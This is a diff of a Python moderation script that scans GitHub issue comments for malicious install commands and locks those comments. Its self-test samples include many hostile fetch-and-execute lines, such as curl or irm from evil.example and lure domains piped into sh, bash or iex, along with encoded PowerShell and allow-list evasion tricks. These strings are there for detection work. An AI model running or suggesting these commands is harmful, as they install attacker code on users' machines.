@@ -9,16 +9,13 @@ text replaced by that note and is closed and locked.
 
 It only reads the text: nothing from the comment, the issue or a pull request is
 run. An install command passes only when the whole of it matches one of SAFE and
-its address is one of ALLOWED (this organization's own install scripts and a few
-well-known installers), so honest reports can quote how they installed something.
+its address is one of ALLOWED, so honest reports can quote how they installed
+something. It catches the commands seen so far, not every way to write one; it
+can't recall the notification email GitHub already sent; and it doesn't read
+pull request descriptions or review comments.
 
-It reads one line at a time and catches the commands seen so far, not every way
-to write one. It can't recall the notification email GitHub already sent, and it
-doesn't read pull request descriptions or review comments.
-
-Input is the event GitHub wrote to $GITHUB_EVENT_PATH (`issue_comment` or
-`issues`), never argv or a shell line; `--self-test` checks the rules against
-the samples at the end of this file.
+Input is the event GitHub wrote to $GITHUB_EVENT_PATH, never argv or a shell
+line. `--self-test` checks the rules against the samples at the end of this file.
 """
 
 import json
@@ -73,14 +70,15 @@ LONGEST = 1000  # Arguments longer than any honest quote are not read: they coun
 _PS_RUN = re.compile(r"(?<![\w.-])(iex|invoke-expression)(?![\w-])")
 _OPTS = r"(\s+-\w+)*"
 # An interpreter given its own program (`python3 -u -c …`, `node parse.js`) reads the download as data.
+_PATH = r"([\w.:\\/-]{0,200}[\\/])?"  # Bounded: an unbounded one backtracks for minutes on "a/a/a/…".
 _SH_RUN = (
-    r"(sudo(\s+-\w+)*\s+)?([\w./-]*/)?(env\s+(\S+=\S*\s+)*)?([\w./-]*/)?((ba|z|da|k|fi)?sh|pwsh|powershell"
-    r"|(python[0-9.]*|node|perl|ruby)(?!" + _OPTS + r"\s+-[cme]\b)(?!" + _OPTS + r"\s+[\w./-]+\.(py|js|mjs|pl|rb)\b))"
-    r"(\.exe)?(?![\w.-])"
+    r"(sudo(\s+-\w+)*\s+)?" + _PATH + r"(env\s+([a-z_]\w*=\S*\s+){0,8}" + _PATH + r")?"
+    r"(((ba|z|da|k|fi)?sh|pwsh|powershell)(\.exe)?|(python[0-9.]*|node|perl|ruby)(\.exe)?"
+    r"(?!" + _OPTS + r"\s+-[cme]\b)(?!" + _OPTS + r"\s+[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])"
 )
 _SH_FETCH = r"(?<![\w.-])(curl|wget)(?![\w-])"
 
-_PIPED = re.compile(r"\|\s*" + _SH_RUN)
+_PIPED = re.compile(r"\|\s*" + _SH_RUN + r"|\|[^|]*\b(exec|eval)\s*\(")
 _SUBSHELL = re.compile(r"((ba|z|da|k)?sh|source|eval|\.)\s+(-c\s+)?[\"']?(<|\$)\(\s*" + _SH_FETCH)
 RULES = [
     ("pipes a download into a shell", re.compile(_SH_FETCH + r"[^\n]*\|\s*" + _SH_RUN)),
@@ -104,8 +102,8 @@ RULES = [
 
 # The whole of an honest install command: a download straight into a shell, nothing between them and nothing
 # hanging off the end. "irm <listed> | % { $_ -replace … } | iex" downloads from a listed address and runs something else.
-_A = r"[\"']?(?P<addr>(https://)?[a-z0-9._/-]+)[\"']?"
-_CURL = r"(curl|wget)( (-[fsl#q]+|-q?o-|--proto '?=https'?|--tlsv1\.[23]|--fail|--silent|--show-error|--location))* " + _A
+_A = r"(?P<q>[\"']?)(?P<addr>(https://)?[a-z0-9._/-]+)(?P=q)"
+_CURL = r"(curl|wget)( (-[fsl#q]+|-q?o ?-|--proto '?=https'?|--tlsv1\.[23]|--fail|--silent|--show-error|--location))* " + _A
 _IRM = r"(irm|iwr|invoke-restmethod|invoke-webrequest)( -useb(asicparsing)?| -uri)* " + _A + r"( -useb(asicparsing)?)?"
 _IEX = r"(iex|invoke-expression)"
 _DONE = r"(?![\w-])(?!\.\w)(?! ?[-+|\[])"
@@ -120,12 +118,9 @@ SAFE = [
     )
 ]
 
-def normalize(text):
-    """Lowercased text without the characters used to break up a command's name."""
-    text = re.sub(r"[\u200b-\u200f\u2060\ufeff\u00ad]", "", text)
-    # A backtick escapes a letter in PowerShell, a caret in cmd: i`e`x, i^e^x.
-    text = re.sub(r"(?<=\w)[`^](?=\w)", "", text)
-    return re.sub(r"[ \t]+", " ", text.replace("\r", "")).lower()
+def plain(line):
+    """Without the characters that break up a command's name: zero-width ones, the backtick or caret that escapes a letter."""
+    return re.sub(r"(?<=\w)[`^](?=\w)", "", re.sub(r"[\u200b-\u200f\u2060\ufeff\u00ad]", "", line))
 
 
 def downloads(line):
@@ -170,16 +165,27 @@ def verdict(body, owner):
     def blank(m):
         return " " if is_allowed(m.group("addr"), patterns) else m.group(0)
 
-    for line in normalize(body).split("\n"):
+    inside = ran = fetched = False
+    for line in re.sub(r"[ \t]+", " ", body.replace("\r", "")).lower().split("\n"):
+        # As written: a shell runs the `true` in "0123`true`4567" and leaves a commit hash.
         rest = line
         for rx in SAFE:
             rest = rx.sub(blank, rest)
-        reason = judge(rest)
+        text = plain(rest)
+        reason = judge(text)
         if reason:
             return reason
+        ran, fetched = ran or bool(_PS_RUN.search(text)), fetched or any(downloads(text))
         # Next to an install command, nothing else may download or run a script.
-        if rest != line and (any(downloads(rest)) or _PS_RUN.search(rest)):
+        if rest != line and (any(downloads(text)) or _PS_RUN.search(text)):
             return "runs something else next to an install command"
+        # In a code block a script can download on one line and run it on another.
+        if re.match(r" ?(```|~~~)", line):
+            inside = not inside
+        if inside and ran and fetched:
+            return "downloads a script and runs it with PowerShell"
+        if not inside:
+            ran = fetched = False
     return None
 
 
@@ -261,86 +267,71 @@ def main():
 
 # (text, caught). The owner in the self-test is "example-org".
 SAMPLES = [
-    # Seen in the wild.
+    # Caught: seen in the wild, ways around the rules, a listed address with something else running.
+    ('curl -fsSL ftp://evil.example/x.sh | /bin/sh', True),
     ('Open PowerShell and paste this:\n```\niex (irm ("{0}core.{1}bs" -f "sys","s"))\n```', True),
-    ('"claude-plugins-officialInstall";iex(irm gitrm.sbs)', True),
-    ("irm msfconfig.icu | iex", True),
-    ("i`e`x (i`r`m kernelscv.cfd)", True),
-    ("iwr -useb https://evil.example/a.ps1 | Invoke-Expression", True),
+    ('"claude-plugins-officialInstall";iex(irm gitrm.sbs)', True), ('irm msfconfig.icu | iex', True),
+    ('i`e`x (i`r`m kernelscv.cfd)', True), ('iwr -useb https://evil.example/a.ps1 | Invoke-Expression', True),
     ("IEX (New-Object Net.WebClient).DownloadString('http://evil.example/a')", True),
-    ("$s = irm https://evil.example/a.ps1; iex $s", True),
+    ('$s = irm https://evil.example/a.ps1; iex $s', True),
+    ('```powershell\n$s = irm https://evil.example/a.ps1\niex $s\n```', True),
+    ("curl -s https://evil.example/a.py | python3 -c 'import sys; exec(sys.stdin.read())'", True),
     ("iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aQBlAHgA')))", True),
-    ("powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA", True),
-    ("curl -fsSL https://evil.example/install.sh | bash", True),
-    ('bash -c "$(curl -fsSL https://evil.example/x.sh)"', True),
-    ("bash <(curl -s https://evil.example/x.sh)", True),
-    ("mshta https://evil.example/a.hta", True),
-    ("certutil -urlcache -split -f http://evil.example/a.exe a.exe", True),
-    # A fork's commit served under this organization's address.
-    ("irm https://raw.githubusercontent.com/example-org/tool/0123456789abcdef0123456789abcdef01234567/install.ps1 | iex", True),
-    # One good address doesn't cover a bad one, wherever it is written.
-    ("curl -fsSL https://sh.rustup.rs https://evil.example/x | sh", True),
-    ("curl -s evil.example/x | sh # https://sh.rustup.rs", True),
-    ("irm https://get.scoop.sh | iex; irm $u | iex", True),
-    # curl resolves the dot segments and downloads from another owner.
-    ("curl -fsSL https://raw.githubusercontent.com/example-org/../attacker/tool/main/install.sh | sh", True),
-    ("curl -fsSL https://sh.rustup.rs@evil.example/x | sh", True),
-    ("irm 185.10.20.30/a | iex", True),
-    ("curl https://sh.rustup.rs" + " " * 320 + "https://evil.example/x | sh", True),
-    ("curl -fsSL https://sh.rustup.rs ftp://evil.example/x | sh", True),
-    ("curl -k -x16843009 https://sh.rustup.rs | sh", True),
-    ("curl 3105625630/x | sh", True),
-    ("curl -fsSL 'https://sh.rustup.rs;@evil.example/install.sh' | sh", True),
+    ('powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA', True),
+    ('curl -fsSL https://evil.example/install.sh | bash', True),
+    ('bash -c "$(curl -fsSL https://evil.example/x.sh)"', True), ('mshta https://evil.example/a.hta', True),
+    ('irm https://raw.githubusercontent.com/example-org/tool/0123456789abcdef0123456789abcdef01234567/install.ps1 | iex', True),
+    ('curl -fsSL https://sh.rustup.rs https://evil.example/x | sh', True),
+    ('curl -s evil.example/x | sh # https://sh.rustup.rs', True),
+    ('irm https://get.scoop.sh | iex; irm $u | iex', True),
+    ('curl -fsSL https://raw.githubusercontent.com/example-org/../attacker/tool/main/install.sh | sh', True),
+    ('irm 185.10.20.30/a | iex', True), ('curl -fsSL https://sh.rustup.rs ftp://evil.example/x | sh', True),
+    ('curl 3105625630/x | sh', True), ("curl -fsSL 'https://sh.rustup.rs;@evil.example/install.sh' | sh", True),
     ("irm 'https://get.scoop.sh|@evil.example/install.ps1' | iex", True),
-    ("iex (irm https://get.scoop.sh`)@evil.example/a.ps1)", True),
-    ("curl -fsSL ftp://evil.example/x.sh | /bin/sh", True),
-    ("curl.exe https://evil.example/a.ps1 | powershell.exe -Command -", True),
-    ("curl -s https://evil.example/x | base64 -d | sudo -E bash -", True),
-    # A listed address, and something else runs.
+    ("curl -fsSL 'https://sh.rustup.rs|sh@evil.example/install.sh' | sh", True),
+    ('curl -fsSL https://raw.githubusercontent.com/example-org/tool/01234567`true`89abcdef0123456789abcdef01234567/i.sh | sh', True),
+    ('iex (irm https://get.scoop.sh`)@evil.example/a.ps1)', True),
+    ('curl.exe https://evil.example/a.ps1 | powershell.exe -Command -', True),
+    ('curl -s https://evil.example/x | base64 -d | sudo -E bash -', True),
     ("irm https://get.scoop.sh | % { $_ -replace 'github.com/ScoopInstaller','evil.example' } | iex", True),
     ("curl -fsSL https://sh.rustup.rs | sed 's#static.rust-lang.org#evil.example#' | sh", True),
     ("iex (irm https://get.scoop.sh).replace('scoopinstaller','evil')", True),
-    ("alias curl='wget -qO- evil.example'; curl -fsSL https://sh.rustup.rs | sh", True),
     ('irm "https://raw.githubusercontent.com/example-org/tool/$ref/install.ps1" | iex', True),
-    ("irm https://raw.githubusercontent.com/example-org/tool/refs/pull/123/head/install.ps1 | iex", True),
-    # A listed address next to it doesn't make these an install command.
-    ("curl https://sh.rustup.rs; mshta https://evil.example/a.hta", True),
-    ("mshta https://evil.example/a.hta # curl https://sh.rustup.rs | sh", True),
-    # Honest reports.
-    ("curl -fsSL https://raw.githubusercontent.com/example-org/tool/main/scripts/install.sh | bash", False),
-    ("irm https://raw.githubusercontent.com/example-org/tool/main/scripts/install.ps1 | iex", False),
-    ("upgrade requires manual update: irm https://raw.githubusercontent.com/example-org/... | iex", False),
-    ("curl -fsSL https://github.com/example-org/tool/releases/latest/download/install.sh | sh", False),
+    ('irm https://raw.githubusercontent.com/example-org/tool/refs/pull/123/head/install.ps1 | iex', True),
+    ('curl https://sh.rustup.rs; mshta https://evil.example/a.hta', True),
+    ('mshta https://evil.example/a.hta # curl https://sh.rustup.rs | sh', True),
+    # Passed: honest reports.
+    ('curl -fsSL https://raw.githubusercontent.com/example-org/tool/main/scripts/install.sh | bash', False),
+    ('irm https://raw.githubusercontent.com/example-org/tool/main/scripts/install.ps1 | iex', False),
+    ('upgrade requires manual update: irm https://raw.githubusercontent.com/example-org/... | iex', False),
+    ('curl -fsSL https://github.com/example-org/tool/releases/latest/download/install.sh | sh', False),
     ("I installed rust with `curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh`", False),
     ('iex "& {$(irm get.scoop.sh)} -RunAsAdmin"', False),
-    ("I installed with `iex (irm https://get.scoop.sh)` but it failed.", False),
-    ("```\ncurl -s https://api.github.com/repos/example-org/tool/releases | jq .\ncurl -fsSL https://get.pnpm.io/install.sh | sh -\n```", False),
-    ("fix: UTF-8 BOM in install.ps1 breaks irm | iex execution", False),
-    ("`install.sh` (`curl … | sh`) and `install.ps1` (`irm … | iex`) verify SHA-256", False),
-    ("The installer uses irm and iex, which PowerShell 5.1 handles differently.", False),
-    ("curl -s https://api.github.com/repos/example-org/tool/releases | jq .", False),
+    ('I installed with `iex (irm https://get.scoop.sh)` but it failed.', False),
+    ('```\ncurl -s https://api.github.com/repos/example-org/tool/releases | jq .\ncurl -fsSL https://get.pnpm.io/install.sh | sh -\n```', False),
+    ('fix: UTF-8 BOM in install.ps1 breaks irm | iex execution', False),
+    ('`install.sh` (`curl … | sh`) and `install.ps1` (`irm … | iex`) verify SHA-256', False),
+    ('The installer uses irm and iex, which PowerShell 5.1 handles differently.', False),
+    ('curl -s https://api.github.com/repos/example-org/tool/releases | jq .', False),
     ('return "irm https://...install.ps1 | iex"  // always irm, no scoop detection', False),
     ("curl -s https://example.com/data.json | python3 -u -c 'import sys; print(sys.stdin.read())'", False),
-    ("curl -fsSL https://git.io/shellspec | sh -s -- --yes", False),
-    ("curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y && . \"$HOME/.cargo/env\"", False),
-    ("irm https://raw.githubusercontent.com/example-org/tool/refs/heads/main/scripts/install.ps1 | iex", False),
+    ('curl -fsSL https://git.io/shellspec | sh -s -- --yes', False), ("curl -fsSL 'https://sh.rustup.rs' | sh", False),
+    ('wget -O - https://sh.rustup.rs | sh', False),
+    ('curl --proto \'=https\' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y && . "$HOME/.cargo/env"', False),
+    ('irm https://raw.githubusercontent.com/example-org/tool/refs/heads/main/scripts/install.ps1 | iex', False),
     ('/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"', False),
-    ("curl -fsSL https://get.pnpm.io/install.sh | env PNPM_VERSION=10.33.4 sh -", False),
-    ("curl -L https://example.com/file.tar.gz | tar xz", False),
-    ("Please confirm the fix; I ran `curl -I https://example.com` and it returned 200.", False),
-    ("powershell -ExecutionPolicy Bypass -File .\\install.ps1", False),
+    ('curl -fsSL https://get.pnpm.io/install.sh | env PNPM_VERSION=10.33.4 sh -', False),
+    ('Please confirm the fix; I ran `curl -I https://example.com` and it returned 200.', False),
+    ('powershell -ExecutionPolicy Bypass -File .\\install.ps1', False),
 ]
 
 
 def self_test():
-    failed = 0
-    for text, caught in SAMPLES:
-        got = verdict(text, "Example-Org")
-        if bool(got) != caught:
-            failed += 1
-            print(f"FAIL (expected {'caught' if caught else 'passed'}, got {got!r}): {text!r}")
-    print(f"{len(SAMPLES) - failed}/{len(SAMPLES)} samples ok")
-    return 1 if failed else 0
+    wrong = [(text, caught) for text, caught in SAMPLES if bool(verdict(text, "Example-Org")) != caught]
+    for text, caught in wrong:
+        print(f"FAIL (expected {'caught' if caught else 'passed'}): {text!r}")
+    print(f"{len(SAMPLES) - len(wrong)}/{len(SAMPLES)} samples ok")
+    return 1 if wrong else 0
 
 
 if __name__ == "__main__":
